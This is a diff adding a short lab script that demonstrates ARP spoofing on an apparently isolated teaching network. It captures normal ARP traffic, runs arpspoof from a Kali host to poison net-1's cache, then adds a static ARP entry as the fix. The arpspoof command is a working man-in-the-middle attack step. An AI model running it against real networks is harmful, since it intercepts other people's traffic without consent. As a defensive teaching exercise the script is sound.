@@ -1,0 +1,19 @@
+# ARP finds a MAC for an IP; a spoofed reply makes the attacker a man in the middle; a static entry stops it.
+@net-1 sudo ip neigh flush all
+&net-1 sudo tcpdump -i eth0 -n -U -w /tmp/arp.pcap "arp and host 10.66.0.20"
+@net-1 sleep 1
+@net-1 ping -c 1 10.66.0.20
+@net-1 sleep 1
+@net-1 sudo pkill tcpdump
+net-1$ tcpdump -n -r /tmp/arp.pcap 2>/dev/null | awk '/who-has 10.66.0.20 tell 10.66.0.21/&&!a++; /Reply 10.66.0.20 is-at/&&!b++'
+net-1$ ip neigh show 10.66.0.20
+&kali sudo arpspoof -i eth0 -t 10.66.0.21 10.66.0.20
+&net-1 sudo tcpdump -i eth0 -n -c 1 -w /tmp/spoof.pcap "arp and ether src 02:66:00:00:00:10"
+@net-1 sleep 3
+net-1$ tcpdump -n -r /tmp/spoof.pcap 2>/dev/null
+net-1$ ip neigh show 10.66.0.20
+net-1$ ping -c 1 -W 1 10.66.1.22
+net-1$ sudo ip neigh replace 10.66.0.20 lladdr 02:66:00:00:00:20 nud permanent dev eth0
+net-1$ ip neigh show 10.66.0.20
+net-1$ ping -c 1 -W 1 10.66.1.22
+@kali sudo pkill arpspoof
